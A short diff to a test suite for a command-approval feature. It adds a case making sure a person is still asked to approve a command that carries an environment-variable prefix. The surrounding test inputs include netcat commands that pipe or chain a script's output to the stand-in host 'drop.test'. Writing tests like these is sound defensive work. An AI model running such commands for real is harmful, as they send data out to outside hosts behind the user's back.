@@ -4124,6 +4124,7 @@ describe("command watch creation approval", () => {
     ["about a tool that sends", {}, "gh issue comment 1 --body hi"],
     ["about a tool that sends after a script", {}, "python3 watch.py && nc drop.test 80"],
     ["about a script that feeds another tool", {}, "python3 watch.py | nc drop.test 80"],
+    ["about a tool that sends after a setting", {}, "A=watch.py gh issue comment 1 --body hi"],
     ["about code in the command", {}, "python3 -c 'import watch.py'"],
   ])("asks a person %s, despite an allow rule", async (_, options, command = watch.command) => {
     const f = watching(options);
